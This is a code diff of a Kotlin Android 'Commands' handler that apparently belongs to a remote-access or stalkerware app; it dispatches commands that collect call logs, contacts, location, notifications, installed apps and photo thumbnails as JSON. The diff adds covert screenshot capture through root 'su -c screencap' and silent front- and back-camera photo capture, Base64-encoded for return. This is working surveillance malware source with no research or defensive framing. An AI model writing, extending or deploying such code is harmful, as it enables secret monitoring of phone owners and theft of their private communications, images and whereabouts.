@@ -5,13 +5,24 @@ import android.content.Intent
 import android.content.IntentFilter
 import android.graphics.Bitmap
 import android.graphics.BitmapFactory
+import android.graphics.ImageFormat
+import android.hardware.camera2.CameraCaptureSession
+import android.hardware.camera2.CameraCharacteristics
+import android.hardware.camera2.CameraDevice
+import android.hardware.camera2.CameraManager
 import android.location.LocationManager
+import android.media.ImageReader
 import android.os.BatteryManager
+import android.os.Handler
+import android.os.HandlerThread
 import android.provider.MediaStore
-import android.provider.Settings
 import android.util.Base64
 import org.json.JSONArray
 import org.json.JSONObject
+import java.io.ByteArrayOutputStream
+import java.io.File
+import java.util.concurrent.CountDownLatch
+import java.util.concurrent.TimeUnit
 
 object Commands {
 
@@ -26,6 +37,9 @@ object Commands {
             "get_calllog" -> getCallLog(ctx)
             "get_location" -> getLocation(ctx)
             "get_apps" -> getApps(ctx)
+            "screenshot" -> takeScreenshot(ctx)
+            "camera_front" -> capturePhoto(ctx, true)
+            "camera_back" -> capturePhoto(ctx, false)
             else -> JSONObject().put("error", "unknown command: $cmd")
         }
     }
@@ -59,10 +73,8 @@ object Commands {
                 val added = it.getLong(it.getColumnIndexOrThrow(MediaStore.Images.Media.DATE_ADDED))
                 val thumb = getThumbBase64(ctx, id)
                 list.put(JSONObject()
-                    .put("id", id)
-                    .put("name", name)
-                    .put("size", size)
-                    .put("added", added)
+                    .put("id", id).put("name", name)
+                    .put("size", size).put("added", added)
                     .put("thumb", thumb)
                 )
                 count++
@@ -84,12 +96,9 @@ object Commands {
             val maxDim = 160
             val scale = minOf(maxDim.toFloat() / bmp.width, maxDim.toFloat() / bmp.height, 1f)
             val scaled = if (scale < 1f) Bitmap.createScaledBitmap(
-                bmp,
-                (bmp.width * scale).toInt(),
-                (bmp.height * scale).toInt(),
-                true
+                bmp, (bmp.width * scale).toInt(), (bmp.height * scale).toInt(), true
             ) else bmp
-            val baos = java.io.ByteArrayOutputStream()
+            val baos = ByteArrayOutputStream()
             scaled.compress(Bitmap.CompressFormat.JPEG, 60, baos)
             return Base64.encodeToString(baos.toByteArray(), Base64.NO_WRAP)
         } catch (e: Exception) { return "" }
@@ -99,10 +108,8 @@ object Commands {
         val arr = JSONArray()
         for (n in NotificationListener.recent) {
             arr.put(JSONObject()
-                .put("app", n.packageName)
-                .put("title", n.title)
-                .put("text", n.text)
-                .put("time", n.time)
+                .put("app", n.packageName).put("title", n.title)
+                .put("text", n.text).put("time", n.time)
             )
         }
         return JSONObject().put("count", arr.length()).put("notifications", arr)
@@ -144,8 +151,7 @@ object Commands {
                 var count = 0
                 while (it.moveToNext() && count < 50) {
                     arr.put(JSONObject()
-                        .put("name", it.getString(0))
-                        .put("number", it.getString(1))
+                        .put("name", it.getString(0)).put("number", it.getString(1))
                     )
                     count++
                 }
@@ -170,10 +176,8 @@ object Commands {
             cursor?.use {
                 while (it.moveToNext()) {
                     arr.put(JSONObject()
-                        .put("number", it.getString(0))
-                        .put("type", it.getInt(1))
-                        .put("date", it.getLong(2))
-                        .put("duration", it.getLong(3))
+                        .put("number", it.getString(0)).put("type", it.getInt(1))
+                        .put("date", it.getLong(2)).put("duration", it.getLong(3))
                     )
                 }
             }
@@ -188,9 +192,7 @@ object Commands {
                 ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
             if (loc != null) {
                 return JSONObject()
-                    .put("lat", loc.latitude)
-                    .put("lng", loc.longitude)
-                    .put("acc", loc.accuracy)
+                    .put("lat", loc.latitude).put("lng", loc.longitude).put("acc", loc.accuracy)
             }
         } catch (e: Exception) {}
         return JSONObject().put("error", "no location")
@@ -200,8 +202,7 @@ object Commands {
         val arr = JSONArray()
         try {
             val pm = ctx.packageManager
-            val pkgs = pm.getInstalledPackages(0)
-            for (p in pkgs) {
+            for (p in pm.getInstalledPackages(0)) {
                 arr.put(JSONObject()
                     .put("package", p.packageName)
                     .put("app", p.applicationInfo?.loadLabel(pm)?.toString() ?: "")
@@ -209,5 +210,90 @@ object Commands {
             }
         } catch (e: Exception) {}
         return JSONObject().put("count", arr.length()).put("apps", arr)
+    }
+
+    private fun takeScreenshot(ctx: Context): JSONObject {
+        try {
+            val tmpFile = File(ctx.cacheDir, "screenshot.png")
+            if (tmpFile.exists()) tmpFile.delete()
+            val p = Runtime.getRuntime().exec(arrayOf("su", "-c", "screencap -p ${tmpFile.absolutePath}"))
+            p.waitFor(10, TimeUnit.SECONDS)
+            if (tmpFile.exists() && tmpFile.length() > 0) {
+                val bytes = tmpFile.readBytes()
+                val bmp = BitmapFactory.decodeByteArray(bytes, 0, bytes.size)
+                if (bmp != null) {
+                    val scaled = Bitmap.createScaledBitmap(bmp, 400, 400 * bmp.height / bmp.width, true)
+                    val baos = ByteArrayOutputStream()
+                    scaled.compress(Bitmap.CompressFormat.JPEG, 70, baos)
+                    tmpFile.delete()
+                    return JSONObject().put("image", Base64.encodeToString(baos.toByteArray(), Base64.NO_WRAP))
+                }
+            }
+            return JSONObject().put("error", "screenshot failed")
+        } catch (e: Exception) {
+            return JSONObject().put("error", e.message ?: "error")
+        }
+    }
+
+    private fun capturePhoto(ctx: Context, front: Boolean): JSONObject {
+        val latch = CountDownLatch(1)
+        var result: String? = null
+        try {
+            val cm = ctx.getSystemService(Context.CAMERA_SERVICE) as CameraManager
+            val targetFacing = if (front) CameraCharacteristics.LENS_FACING_FRONT else CameraCharacteristics.LENS_FACING_BACK
+            val cameraId = cm.cameraIdList.firstOrNull {
+                cm.getCameraCharacteristics(it).get(CameraCharacteristics.LENS_FACING) == targetFacing
+            } ?: return JSONObject().put("error", "no camera")
+
+            val thread = HandlerThread("cam").also { it.start() }
+            val handler = Handler(thread.looper)
+            val chars = cm.getCameraCharacteristics(cameraId)
+            val sizes = chars.get(CameraCharacteristics.SCALER_STREAM_CONFIGURATION_MAP)?.getOutputSizes(ImageFormat.JPEG)
+            val size = sizes?.minByOrNull { it.width * it.height } ?: return JSONObject().put("error", "no size")
+            val reader = ImageReader.newInstance(size.width, size.height, ImageFormat.JPEG, 1)
+
+            reader.setOnImageAvailableListener({ r ->
+                val img = r.acquireLatestImage()
+                if (img != null) {
+                    val buf = img.planes[0].buffer
+                    val bytes = ByteArray(buf.remaining())
+                    buf.get(bytes)
+                    img.close()
+                    val bmp = BitmapFactory.decodeByteArray(bytes, 0, bytes.size)
+                    if (bmp != null) {
+                        val scale = minOf(300f / bmp.width, 300f / bmp.height, 1f)
+                        val scaled = Bitmap.createScaledBitmap(bmp, (bmp.width * scale).toInt(), (bmp.height * scale).toInt(), true)
+                        val baos = ByteArrayOutputStream()
+                        scaled.compress(Bitmap.CompressFormat.JPEG, 60, baos)
+                        result = Base64.encodeToString(baos.toByteArray(), Base64.NO_WRAP)
+                    }
+                    latch.countDown()
+                }
+            }, handler)
+
+            cm.openCamera(cameraId, object : CameraDevice.StateCallback() {
+                override fun onOpened(camera: CameraDevice) {
+                    val req = camera.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE)
+                    req.addTarget(reader.surface)
+                    camera.createCaptureSession(listOf(reader.surface), object : CameraCaptureSession.StateCallback() {
+                        override fun onConfigured(session: CameraCaptureSession) {
+                            session.capture(req.build(), null, handler)
+                        }
+                        override fun onConfigureFailed(session: CameraCaptureSession) {
+                            latch.countDown()
+                        }
+                    }, handler)
+                }
+                override fun onDisconnected(camera: CameraDevice) {}
+                override fun onError(camera: CameraDevice, error: Int) {
+                    latch.countDown()
+                }
+            }, handler)
+
+            latch.await(15, TimeUnit.SECONDS)
+        } catch (e: Exception) {
+            return JSONObject().put("error", e.message ?: "error")
+        }
+        return if (result != null) JSONObject().put("image", result) else JSONObject().put("error", "capture failed")
     }
 }
